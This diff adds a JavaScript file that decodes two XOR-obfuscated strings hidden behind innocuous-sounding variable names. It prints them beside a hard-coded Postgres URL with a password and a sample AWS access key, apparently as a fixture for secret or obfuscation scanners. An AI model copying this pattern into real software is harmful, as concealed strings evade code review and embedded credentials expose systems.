@@ -1,0 +1,7 @@
+
+var catalogFrameTableSparseMatrixV5x5e=["104,33,226,216,100,71,239,5,62,187,144,16,238,183,210,239,136,27,129,27,81,66,53,66,126,84,115,92,73,196,52,224,233,61,134,172,90,63,104,86,204".split(",").map(Number),"181,196,55,141,184,136,245,177,46,211,209,39,116,108,126,147,149,29,62,17,4,82,171,75,43,20,88,134,163,133,203,88,50,176,238,59,50,208,199,68,160,140".split(",").map(Number)];var sessionKeyMaskSparseEpochOps759zf="215,191,107,184,28,99,241,110,92,221,208,2,4,121,101,86,176,106,150,230,239,221,64,54,162,182,207,193,166,126,234,106,122,158,13,58,182,205,180,241,119,65,184,167,10,60,208,130,231,177,192,181,239,41,57,205,236,198,38,14,61,12,204,172".split(",").map(Number);function resolveBundleSlotFrozenCatalogV1n3z(i){var e=catalogFrameTableSparseMatrixV5x5e[i],k=sessionKeyMaskSparseEpochOps759zf,kl=k.length,o=new Uint8Array(e.length);for(var j=0;j<e.length;j++){var kb=k[(j+i*31)%kl],ks=k[(i*7+(j>>2))%kl];o[j]=(e[j]^(kb^((ks+i*73+j*19)&255)))&255;}return typeof Buffer!=="undefined"?Buffer.from(o).toString("utf8"):(typeof TextDecoder!=="undefined"?new TextDecoder().decode(o):String.fromCharCode.apply(null,Array.from(o)));}var _blaS=resolveBundleSlotFrozenCatalogV1n3z;var _blaT=catalogFrameTableSparseMatrixV5x5e;
+const A = (resolveBundleSlotFrozenCatalogV1n3z(0));
+const B = (resolveBundleSlotFrozenCatalogV1n3z(1));
+const C = "postgres://admin:hunter2@db.example.com:5432/prod";
+const D = "AKIAIOSFODNN7EXAMPLE";
+console.log(A, B, C, D);
